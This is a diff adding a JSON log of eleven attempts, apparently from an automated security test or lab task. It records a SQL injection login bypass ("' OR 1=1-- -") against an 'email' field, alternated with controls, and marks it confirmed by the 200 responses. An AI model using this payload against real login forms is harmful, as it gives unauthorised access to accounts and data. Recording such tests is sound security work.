@@ -1,0 +1,17 @@
+{
+  "task": "t-2",
+  "count": 11,
+  "attempts": [
+    {"seq": 1, "phase": "RECON", "param": "email", "payload": "(baseline)", "method": "POST", "status": 401, "elapsedMs": 15, "length": 26, "verdict": "Baseline"},
+    {"seq": 2, "phase": "CONFIRM", "param": "email", "payload": "test@test.com' OR 1=1-- -", "method": "POST", "status": 200, "elapsedMs": 50, "length": 784, "verdict": "Confirmed"},
+    {"seq": 3, "phase": "CONFIRM", "param": "email", "payload": "1", "method": "POST", "status": 401, "elapsedMs": 42, "length": 26, "verdict": "Control"},
+    {"seq": 4, "phase": "CONFIRM", "param": "email", "payload": "test@test.com' OR 1=1-- -", "method": "POST", "status": 200, "elapsedMs": 62, "length": 784, "verdict": "Confirmed"},
+    {"seq": 5, "phase": "CONFIRM", "param": "email", "payload": "1", "method": "POST", "status": 401, "elapsedMs": 39, "length": 26, "verdict": "Control"},
+    {"seq": 6, "phase": "CONFIRM", "param": "email", "payload": "test@test.com' OR 1=1-- -", "method": "POST", "status": 200, "elapsedMs": 64, "length": 784, "verdict": "Confirmed"},
+    {"seq": 7, "phase": "CONFIRM", "param": "email", "payload": "1", "method": "POST", "status": 401, "elapsedMs": 29, "length": 26, "verdict": "Control"},
+    {"seq": 8, "phase": "CONFIRM", "param": "email", "payload": "test@test.com' OR 1=1-- -", "method": "POST", "status": 200, "elapsedMs": 34, "length": 784, "verdict": "Confirmed"},
+    {"seq": 9, "phase": "CONFIRM", "param": "email", "payload": "1", "method": "POST", "status": 401, "elapsedMs": 26, "length": 26, "verdict": "Control"},
+    {"seq": 10, "phase": "CONFIRM", "param": "email", "payload": "test@test.com' OR 1=1-- -", "method": "POST", "status": 200, "elapsedMs": 35, "length": 784, "verdict": "Confirmed"},
+    {"seq": 11, "phase": "CONFIRM", "param": "email", "payload": "1", "method": "POST", "status": 401, "elapsedMs": 47, "length": 26, "verdict": "Control"}
+  ]
+}
